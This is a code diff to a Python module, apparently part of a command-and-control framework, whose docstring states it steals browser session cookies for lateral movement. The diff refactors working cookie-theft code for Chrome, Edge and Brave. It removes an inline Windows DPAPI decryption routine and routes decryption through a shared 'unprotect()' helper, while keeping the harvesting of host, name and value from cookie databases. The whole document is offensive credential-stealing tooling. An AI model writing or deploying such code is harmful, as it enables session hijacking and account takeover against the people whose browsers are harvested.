@@ -1,9 +1,10 @@
 """Browser cookie extraction — steal session cookies for lateral movement.
 Supports Chrome, Firefox, Edge, Brave across Linux, macOS, Windows.
 
-Firefox stores cookie values in plaintext. Chromium-family cookie values are
-decrypted with DPAPI on Windows for legacy blobs; on Linux and macOS they are
-returned base64-encoded because the key derivation is not implemented.
+Firefox stores cookie values in plaintext. Chromium-family cookie values go
+through the shared `_platform_data.unprotect()` interface, which decrypts
+legacy DPAPI blobs on Windows; on Linux and macOS, and for modern AES-GCM
+blobs, decryption is unavailable and the value is returned base64-encoded.
 """
 
 import base64
@@ -15,6 +16,8 @@ import tempfile
 from collections.abc import Iterator
 from contextlib import contextmanager
 from typing import Any
+
+from c2.modules._platform_data import unprotect
 
 
 @contextmanager
@@ -95,56 +98,17 @@ def harvest_all(domain_filter: str | None = None) -> str:
     return "\n\n".join(results)
 
 
-def _decrypt_chrome_cookie_linux(encrypted_value: bytes) -> str:
-    """Return a Chrome cookie value from Linux.
+def _decrypt_chrome_cookie(encrypted_value: bytes) -> str:
+    """Decode a Chromium cookie value, falling back to base64 of the blob.
 
-    Chrome derives its cookie key from the keyring (or the hardcoded "peanuts"
-    fallback) and encrypts with AES-128-CBC + PBKDF2. That derivation is not
-    implemented here, so the value comes back base64-encoded rather than
-    decrypted. Returning the blob is honest; the previous version looked up the
-    keyring secret and then discarded it, which made the function appear to
-    decrypt.
+    The shared platform interface handles legacy Windows DPAPI blobs. When it
+    reports success the plaintext is returned; otherwise (Linux/macOS,
+    unavailable DPAPI, malformed or modern AES-GCM blobs) the ciphertext is
+    returned base64-encoded, preserving the existing output format.
     """
-    return base64.b64encode(encrypted_value).decode()
-
-
-def _decrypt_chrome_cookie_windows(encrypted_value: bytes) -> str:
-    """Decrypt a legacy Windows Chrome cookie blob with DPAPI.
-
-    Modern Chrome encrypts cookie values with AES-GCM using a key stored in
-    `Local State` (itself DPAPI-protected), so this direct call only applies to
-    older DPAPI blobs. Anything it cannot decrypt falls back to base64 of the
-    ciphertext.
-    """
-    try:
-        import ctypes
-        import ctypes.wintypes
-        
-        class DATA_BLOB(ctypes.Structure):
-            _fields_ = [
-                ("cbData", ctypes.wintypes.DWORD),
-                ("pbData", ctypes.POINTER(ctypes.c_char))
-            ]
-        
-        blob_in = DATA_BLOB(len(encrypted_value), ctypes.create_string_buffer(encrypted_value, len(encrypted_value)))
-        blob_out = DATA_BLOB()
-        
-        if ctypes.windll.crypt32.CryptUnprotectData(
-            ctypes.byref(blob_in),
-            None,
-            None,
-            None,
-            None,
-            0,
-            ctypes.byref(blob_out)
-        ):
-            decrypted = ctypes.string_at(blob_out.pbData, blob_out.cbData)
-            ctypes.windll.kernel32.LocalFree(blob_out.pbData)
-            return decrypted.decode('utf-8', errors='replace')
-        
-    except Exception:
-        pass
-    
+    result = unprotect(encrypted_value)
+    if result.ok and result.value is not None:
+        return result.value
     return base64.b64encode(encrypted_value).decode()
 
 
@@ -189,14 +153,8 @@ def harvest_chrome(domain_filter: str | None = None) -> str:
             lines = [f"Chrome DB: {db_path} ({len(rows)} cookies)"]
             
             for host, name, encrypted_value, expires, is_secure in rows:
-                # Decrypt based on platform
-                if sys.platform == "win32":
-                    value = _decrypt_chrome_cookie_windows(encrypted_value)
-                elif sys.platform == "linux":
-                    value = _decrypt_chrome_cookie_linux(encrypted_value)
-                else:
-                    value = base64.b64encode(encrypted_value).decode()
-                
+                value = _decrypt_chrome_cookie(encrypted_value)
+
                 secure_flag = " [HTTPS]" if is_secure else ""
                 lines.append(f"  {host}{secure_flag} | {name} = {value[:50]}{'...' if len(value) > 50 else ''}")
             
@@ -296,12 +254,8 @@ def harvest_edge(domain_filter: str | None = None) -> str:
         lines = [f"Edge DB: {db_path} ({len(rows)} cookies)"]
         
         for host, name, encrypted_value, expires, is_secure in rows:
-            # Edge uses same encryption as Chrome
-            if sys.platform == "win32":
-                value = _decrypt_chrome_cookie_windows(encrypted_value)
-            else:
-                value = base64.b64encode(encrypted_value).decode()
-            
+            value = _decrypt_chrome_cookie(encrypted_value)
+
             secure_flag = " [HTTPS]" if is_secure else ""
             lines.append(f"  {host}{secure_flag} | {name} = {value[:50]}{'...' if len(value) > 50 else ''}")
         
@@ -343,11 +297,8 @@ def harvest_brave(domain_filter: str | None = None) -> str:
         lines = [f"Brave DB: {db_path} ({len(rows)} cookies)"]
         
         for host, name, encrypted_value, expires, is_secure in rows:
-            if sys.platform == "win32":
-                value = _decrypt_chrome_cookie_windows(encrypted_value)
-            else:
-                value = base64.b64encode(encrypted_value).decode()
-            
+            value = _decrypt_chrome_cookie(encrypted_value)
+
             secure_flag = " [HTTPS]" if is_secure else ""
             lines.append(f"  {host}{secure_flag} | {name} = {value[:50]}{'...' if len(value) > 50 else ''}")
         
